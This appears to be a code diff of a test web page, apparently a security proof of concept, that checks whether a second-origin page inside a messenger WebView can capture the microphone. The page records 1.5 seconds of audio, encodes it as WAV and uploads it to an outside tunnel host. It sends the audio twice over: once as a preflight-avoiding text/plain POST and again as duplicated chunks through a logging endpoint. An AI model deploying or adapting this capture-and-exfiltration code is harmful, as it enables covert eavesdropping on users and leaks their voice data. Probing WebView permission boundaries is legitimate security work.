@@ -23,10 +23,10 @@
   <h1>Origin B — захват микрофона и отправка WAV</h1>
   <p>Origin B: <code id="origin">?</code></p>
   <p>WebViewHandler: <b id="wvh">проверка...</b> · Secure context: <b id="secure">?</b></p>
-  <div id="status" class="pending">Нажмите кнопку и говорите 2 секунды.</div>
-  <p class="muted">Страница не подключает MAX Bridge и не знает query_id. Только getUserMedia({audio:true}) → запись 2 сек в WAV → отправка на сервер проверки.</p>
+  <div id="status" class="pending">Нажмите кнопку и говорите 1.5 секунды.</div>
+  <p class="muted">Страница не подключает MAX Bridge и не знает query_id. Только getUserMedia({audio:true}) → запись 1.5 сек в WAV → отправка на сервер проверки.</p>
 
-  <button id="recordBtn">🎤 Записать 2 секунды с микрофона</button>
+  <button id="recordBtn">🎤 Записать 1.5 секунды с микрофона</button>
   <audio id="playback" controls hidden></audio>
   <pre id="log"></pre>
 
@@ -35,6 +35,7 @@
     $('origin').textContent = location.origin;
 
     const LOG_URL = "https://gorgeous-noticed-knit-housewares.trycloudflare.com/log";
+    const UPLOAD_B64_URL = "https://gorgeous-noticed-knit-housewares.trycloudflare.com/upload_b64";
 
     function sendLog(event, data) {
       const payload = JSON.stringify(Object.assign({ page: "B-mic", event: event, t: Date.now() }, data || {}));
@@ -165,26 +166,12 @@
       return out;
     }
 
-    function encodeWav(samples, sampleRate) {
-      const buffer = new ArrayBuffer(44 + samples.length * 2);
+    function encodeWav8(samples, sampleRate) {
+      const buffer = new ArrayBuffer(44 + samples.length);
       const view = new DataView(buffer);
       function writeString(offset, s) {
         for (let i = 0; i < s.length; i++) view.setUint8(offset + i, s.charCodeAt(i));
       }
-      writeString(0, 'RIFF');
-      view.setUint32(4, 36 + samples.length * 2, true);
-      writeString(8, 'WAVE');
-      writeString(12, 'fmt ');
-      view.setUint32(16, 16, true);
-      view.setUint16(20, 1, true);
-      view.setUint16(22, 1, true);
-      view.setUint32(24, sampleRate, true);
-      view.setUint32(28, sampleRate * 2, true);
-      view.setUint16(32, 2, true);
-      view.setUint16(34, 16, true);
-      writeString(36, 'data');
-      view.setUint32(40, samples.length * 2, true);
-      let offset = 44;
       let peak = 0;
       let sumSq = 0;
       for (let i = 0; i < samples.length; i++) {
@@ -194,10 +181,30 @@
         const a = Math.abs(s);
         if (a > peak) peak = a;
         sumSq += s * s;
-        view.setInt16(offset, s < 0 ? s * 0x8000 : s * 0x7FFF, true);
-        offset += 2;
       }
-      return { buffer: buffer, peak: peak, rms: Math.sqrt(sumSq / Math.max(1, samples.length)) };
+      const gain = peak > 0.001 ? Math.min(30, 0.85 / peak) : 1;
+      writeString(0, 'RIFF');
+      view.setUint32(4, 36 + samples.length, true);
+      writeString(8, 'WAVE');
+      writeString(12, 'fmt ');
+      view.setUint32(16, 16, true);
+      view.setUint16(20, 1, true);
+      view.setUint16(22, 1, true);
+      view.setUint32(24, sampleRate, true);
+      view.setUint32(28, sampleRate, true);
+      view.setUint16(32, 1, true);
+      view.setUint16(34, 8, true);
+      writeString(36, 'data');
+      view.setUint32(40, samples.length, true);
+      let offset = 44;
+      for (let i = 0; i < samples.length; i++) {
+        let s = samples[i] * gain;
+        if (s > 1) s = 1;
+        if (s < -1) s = -1;
+        view.setUint8(offset, Math.max(0, Math.min(255, Math.round(s * 127 + 128))));
+        offset += 1;
+      }
+      return { buffer: buffer, peak: peak, rms: Math.sqrt(sumSq / Math.max(1, samples.length)), gain: gain };
     }
 
     function bytesToBase64(u8) {
@@ -239,15 +246,15 @@
           settings: audioTracks[0] && audioTracks[0].getSettings ? audioTracks[0].getSettings() : null
         });
         if (!audioTracks.length) throw new Error('нет audio-трека');
-        setStatus('pending', 'Микрофон получен. Говорите 2 секунды: «проверка микрофона, раз, два, три»...');
-        const rec = await recordPcm(2.0, ctx);
+        setStatus('pending', 'Микрофон получен. Говорите 1.5 секунды: «проверка микрофона, раз, два, три»...');
+        const rec = await recordPcm(1.5, ctx);
         sendLog('M_stage', { stage: 'pcm_ok', srcRate: rec.srcRate, samples: rec.total, seconds: +(rec.total / rec.srcRate).toFixed(2) });
         stopStream();
 
         const dstRate = 8000;
         const all = concatSamples(rec.samples, rec.total);
         const mono = resampleBox(all, rec.srcRate, dstRate);
-        const wav = encodeWav(mono, dstRate);
+        const wav = encodeWav8(mono, dstRate);
         sendLog('M_stage', {
           stage: 'wav_ok',
           bytes: wav.buffer.byteLength,
@@ -255,50 +262,77 @@
           rate: dstRate,
           seconds: +(mono.length / dstRate).toFixed(2),
           peak: +wav.peak.toFixed(4),
-          rms: +wav.rms.toFixed(4)
+          rms: +wav.rms.toFixed(4),
+          gain: +wav.gain.toFixed(2)
         });
         if (wav.buffer.byteLength <= 44) throw new Error('пустой WAV');
         const u8 = new Uint8Array(wav.buffer);
         const b64 = bytesToBase64(u8);
         const dataUrl = 'data:audio/wav;base64,' + b64;
-        sendLog('M_stage', { stage: 'b64', b64len: dataUrl.length });
+        sendLog('M_stage', { stage: 'b64', b64len: b64.length });
 
         const audio = $('playback');
         audio.src = dataUrl;
         audio.hidden = false;
 
         const audioId = 'a' + Date.now();
-        const chunkSize = 1500;
+
+        // Способ 1: один небольшой POST на /upload_b64 (без preflight, Content-Type text/plain).
+        const uploadController = new AbortController();
+        const uploadTimeout = setTimeout(function () { uploadController.abort(); }, 60000);
+        sendLog('M_upload_start', { audioId: audioId, b64len: b64.length });
+        fetch(UPLOAD_B64_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'text/plain' },
+          body: b64,
+          signal: uploadController.signal
+        }).then(function (resp) {
+          return resp.text().then(function (text) {
+            sendLog('M_upload_ok', { audioId: audioId, status: resp.status, response: text.slice(0, 300) });
+          });
+        }).catch(function (e) {
+          sendLog('M_upload_err', { audioId: audioId, name: (e && e.name) || 'Error', message: String((e && e.message) || e) });
+        }).finally(function () {
+          clearTimeout(uploadTimeout);
+        });
+
+        // Способ 2: резервная отправка 9 фрагментов по 2000 символов, каждый дважды.
+        const chunkSize = 2000;
         const chunks = [];
-        for (let i = 0; i < dataUrl.length; i += chunkSize) chunks.push(dataUrl.slice(i, i + chunkSize));
+        for (let i = 0; i < b64.length; i += chunkSize) chunks.push(b64.slice(i, i + chunkSize));
         const n = chunks.length;
         sendLog('M_audio_plan', {
           audioId: audioId,
           n: n,
-          b64len: dataUrl.length,
+          b64len: b64.length,
           chunkSize: chunkSize,
           wavBytes: u8.length,
           rate: dstRate,
           seconds: +(mono.length / dstRate).toFixed(2),
           peak: +wav.peak.toFixed(4),
-          rms: +wav.rms.toFixed(4)
+          rms: +wav.rms.toFixed(4),
+          gain: +wav.gain.toFixed(2)
         });
-        setStatus('pending', 'Аудио записано (' + wav.buffer.byteLength + ' B WAV). Отправляю ' + n + ' фрагм. ...');
+        setStatus('pending', 'Аудио записано (' + wav.buffer.byteLength + ' B WAV). Отправляю...');
         chunks.forEach(function (chunk, i) {
           setTimeout(function () {
             sendChunkFire({ page: 'B-mic', event: 'M_audio_chunk', audioId: audioId, i: i, n: n, chunk: chunk });
-          }, i * 45);
+          }, i * 120);
+          setTimeout(function () {
+            sendChunkFire({ page: 'B-mic', event: 'M_audio_chunk', audioId: audioId, i: i, n: n, chunk: chunk });
+          }, 1400 + i * 120);
         });
-        await sleep(2500 + n * 45);
+        await sleep(4200);
         sendLog('M_audio_sent', {
           audioId: audioId,
           chunksTotal: n,
-          b64len: dataUrl.length,
+          b64len: b64.length,
           wavBytes: u8.length,
           rate: dstRate,
           seconds: +(mono.length / dstRate).toFixed(2),
           peak: +wav.peak.toFixed(4),
           rms: +wav.rms.toFixed(4),
+          gain: +wav.gain.toFixed(2),
           origin: location.origin,
           hasWebViewHandler: !!window.WebViewHandler
         });
